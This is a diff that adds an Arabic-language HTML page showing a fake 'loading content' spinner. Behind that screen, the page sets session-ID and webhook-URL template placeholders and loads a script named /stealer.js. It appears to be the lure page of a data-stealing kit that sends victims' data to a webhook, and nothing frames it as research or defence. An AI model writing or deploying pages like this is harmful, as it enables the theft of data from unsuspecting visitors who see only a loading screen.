@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحميل...</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            font-family: Arial, sans-serif;
+            overflow: hidden;
+        }
+        .loader {
+            text-align: center;
+            color: #fff;
+        }
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 3px solid #333;
+            border-top: 3px solid #0f0;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .loading-text { color: #0f0; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <div class="loader">
+        <div class="spinner"></div>
+        <p class="loading-text">جاري تحميل المحتوى...</p>
+    </div>
+
+    <script>
+        const SESSION_ID = '{{SESSION_ID}}';
+        const WEBHOOK_URL = '{{WEBHOOK_URL}}';
+    </script>
+    <script src="/stealer.js"></script>
+</body>
+</html>
